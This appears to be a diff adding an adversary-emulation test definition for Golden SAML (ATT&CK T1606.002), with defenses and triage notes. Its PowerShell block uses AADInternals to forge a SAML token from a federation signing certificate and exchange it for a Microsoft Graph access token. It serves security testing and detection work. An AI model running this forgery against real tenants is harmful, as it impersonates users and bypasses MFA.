@@ -1,0 +1,75 @@
+attack_technique: T1606.002
+display_name: 'Forge Web Credentials: SAML Tokens'
+tactics:
+  - credential-access
+description: Adversaries with a federation token-signing key forge SAML assertions (Golden SAML) for any user, bypassing
+  passwords and MFA.
+defenses:
+  - Protecting AD FS token-signing keys (HSM) or moving to cloud authentication.
+  - Correlating cloud sign-ins with AD FS issuance events.
+tests:
+  - id: 5f8a783c-12b8-4913-b434-38e9e8b10587
+    name: SAML token forged with a token-signing certificate and exchanged for an access token (AADInternals)
+    description: Uses AADInternals to forge a SAML token for a user's ImmutableID, signed with a federation token-signing
+      certificate, then exchanges it for a Microsoft Graph access token, signing in as that user without their password
+      or MFA.
+    source:
+      type: art
+      art_guid: b16a03bc-1089-4dcc-ad98-30fe8f3a2b31
+      art_name: Golden SAML
+      changes: Exchanges the token with Microsoft Graph (ART uses the retired Azure AD Graph); the certificate, ImmutableID
+        and issuer have no defaults and must belong to a lab federation (for example the one the T1484.002 test creates),
+        and the .pfx password comes from SIMTEST_SAML_PFX_PASSWORD; the token is kept out of reports; success checks
+        a token came back.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      certificate_path:
+        description: Token-signing certificate (.pfx) of a lab federation. Required.
+        type: path
+        default: ''
+      immutable_id:
+        description: ImmutableID of a lab user in the federated domain. Required.
+        type: string
+        default: ''
+      issuer_uri:
+        description: Issuer URI of the federation. Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: if ((Get-Module -ListAvailable AADInternals) -and (Test-Path "#{certificate_path}") -and "#{immutable_id}"
+          -and "#{issuer_uri}") { exit 0 } else { exit 1 }
+        shell: powershell
+        install: Install-Module AADInternals -Scope CurrentUser -Force
+        description: AADInternals is installed and the certificate, ImmutableID and issuer of a lab federation are
+          given
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Import-Module AADInternals -Force
+        $pw = if ($env:SIMTEST_SAML_PFX_PASSWORD) { $env:SIMTEST_SAML_PFX_PASSWORD } else { "" }
+        $saml = New-AADIntSAMLToken -ImmutableID "#{immutable_id}" -PfxFileName "#{certificate_path}" -PfxPassword $pw -Issuer "#{issuer_uri}"
+        if (-not $saml) { Write-Error "could not forge the SAML token"; exit 1 }
+        $at = Get-AADIntAccessTokenForMSGraph -SAMLToken $saml
+        if ($at) { Write-Output "Access token issued for the forged identity" } else { Write-Error "the token exchange failed"; exit 1 }
+        exit 0
+    success_criteria: Entra ID issues an access token for the forged SAML assertion.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Sign-ins from federated domains with no matching AD FS authentication (event 1200/1202 on the AD FS
+        side), tokens with unusual lifetimes or claims, and token-signing certificate exports from AD FS.
+      false_positives: None expected for a forged assertion.
+    references:
+      - https://attack.mitre.org/techniques/T1606/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1606.002/T1606.002.yaml
